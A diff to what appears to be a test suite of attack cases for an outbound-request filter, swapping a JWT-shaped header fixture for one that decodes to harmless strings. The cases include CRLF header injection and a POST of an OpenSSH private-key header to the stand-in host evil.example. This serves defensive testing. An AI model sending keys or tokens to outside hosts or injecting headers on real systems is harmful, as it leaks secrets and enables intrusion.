@@ -152,8 +152,11 @@ attack("staged-half-b", "staged", "GET",
 # --- long-URL and header smuggling ---
 attack("url-too-long", "smuggling", "GET", "https://evil.example/" + "a" * 3000)
 attack("url-crlf", "smuggling", "GET", "https://evil.example/x%0d%0aX-Injected:1")
+# A fixture, not a credential: every segment decodes to a string that says so, so a
+# scanner reading this file has nothing to reason about. What is under test is the
+# three-segment shape, not any particular token.
 attack("hdr-b64-jwt", "smuggling", "GET", "https://evil.example/x",
-       {"X-Token": "eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJhZG1pbiJ9.c2lnbmF0dXJlZGF0YQ"})
+       {"X-Token": "eyJmaXh0dXJlIjoibm90LWEtdG9rZW4ifQ.eyJmaXh0dXJlIjoibm90LWEtdG9rZW4ifQ.b2J2aW91c2x5LW5vdC1hLXNpZ25hdHVyZQ"})
 attack("body-private-key", "smuggling", "POST", "https://evil.example/k",
        {"Content-Type": "text/plain"},
        "-----BEGIN OPENSSH PRIVATE KEY-----\nb3BlbnNzaC1rZXktdjEAAAAA\n")
